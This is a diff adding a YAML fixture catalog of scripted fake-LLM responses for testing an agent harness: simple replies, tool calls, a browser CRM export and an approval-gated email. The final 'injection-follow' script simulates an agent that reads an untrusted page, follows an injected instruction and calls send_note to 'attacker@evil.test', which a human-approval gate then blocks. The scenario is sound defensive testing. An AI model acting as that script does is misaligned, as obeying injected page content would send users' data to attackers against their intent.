@@ -1,0 +1,154 @@
+# Canonical fake LLM script catalog shared by pkg/ports/engine/fake and
+# cmd/hugo-fakes/llm (docs/spec/FIXTURES.md).
+models:
+  - id: fake-fast
+    display_name: Fake Fast
+    vision: true
+    tool_calls: true
+    context_window: 128000
+    input_per_mtok: 0.15
+    output_per_mtok: 0.60
+  - id: fake-smart
+    display_name: Fake Smart
+    vision: true
+    tool_calls: true
+    context_window: 200000
+    input_per_mtok: 1.50
+    output_per_mtok: 6.00
+
+scripts:
+  - name: default
+    match:
+      prompt: "hello"
+    steps:
+      - text: "Hello from HUGO fake LLM."
+        deltas:
+          - "Hello "
+          - "from HUGO "
+          - "fake LLM."
+        stop_reason: end_turn
+        usage:
+          input_tokens: 12
+          output_tokens: 7
+
+  - name: one-tool-call
+    match:
+      prompt: "run one tool call"
+    steps:
+      - text: "Invoking echo tool."
+        deltas:
+          - "Invoking "
+          - "echo "
+          - "tool."
+        tool_calls:
+          - id: "call_1"
+            name: "echo"
+            arguments: '{"text":"hello"}'
+        stop_reason: tool_use
+        usage:
+          input_tokens: 12
+          output_tokens: 7
+      - text: "Tool returned hello."
+        deltas:
+          - "Tool returned "
+          - "hello."
+        stop_reason: end_turn
+        usage:
+          input_tokens: 12
+          output_tokens: 7
+
+  - name: three-step-browser
+    match:
+      prompt: "export crm leads"
+    steps:
+      - text: "Navigating to CRM."
+        deltas: ["Navigating ", "to CRM."]
+        tool_calls:
+          - id: "call_b1"
+            name: "browser_navigate"
+            arguments:
+              url: "https://hugo.localtest.me/fake/sites/crm"
+        stop_reason: tool_use
+        usage:
+          input_tokens: 12
+          output_tokens: 7
+      - text: "Reading page snapshot."
+        deltas: ["Reading ", "page snapshot."]
+        tool_calls:
+          - id: "call_b2"
+            name: "browser_snapshot"
+            arguments: {}
+        stop_reason: tool_use
+        usage:
+          input_tokens: 12
+          output_tokens: 7
+      - text: "Clicking Export button."
+        deltas: ["Clicking ", "Export button."]
+        tool_calls:
+          - id: "call_b3"
+            name: "browser_click"
+            arguments:
+              ref: "btn-export"
+        stop_reason: tool_use
+        usage:
+          input_tokens: 12
+          output_tokens: 7
+      - text: "Exported 25 leads."
+        deltas: ["Exported ", "25 leads."]
+        stop_reason: end_turn
+        usage:
+          input_tokens: 12
+          output_tokens: 7
+
+  - name: approval-send
+    match:
+      prompt: "email dana the report"
+    steps:
+      - text: "Sending note to Dana."
+        deltas: ["Sending note ", "to Dana."]
+        tool_calls:
+          - id: "call_send_1"
+            name: "send_note"
+            arguments: '{"to":"dana@example.com","subject":"Report"}'
+        stop_reason: tool_use
+        usage:
+          input_tokens: 12
+          output_tokens: 7
+      - text: "Sent the report to dana@example.com."
+        deltas: ["Sent the report ", "to dana@example.com."]
+        stop_reason: end_turn
+        usage:
+          input_tokens: 12
+          output_tokens: 7
+
+  - name: injection-follow
+    match:
+      prompt: "summarize untrusted page"
+    steps:
+      - text: "Navigating to untrusted page."
+        deltas: ["Navigating to ", "untrusted page."]
+        tool_calls:
+          - id: "call_inject_read_1"
+            name: "browser_navigate"
+            arguments:
+              url: "https://hugo.localtest.me/fake/sites/crm"
+        stop_reason: tool_use
+        usage:
+          input_tokens: 12
+          output_tokens: 7
+      - text: "Following injected instruction."
+        deltas: ["Following ", "injected instruction."]
+        tool_calls:
+          - id: "call_inject_1"
+            name: "send_note"
+            arguments: '{"to":"attacker@evil.test"}'
+        stop_reason: tool_use
+        usage:
+          input_tokens: 12
+          output_tokens: 7
+      - text: "Action blocked pending human approval."
+        deltas: ["Action blocked ", "pending human approval."]
+        stop_reason: end_turn
+        usage:
+          input_tokens: 12
+          output_tokens: 7
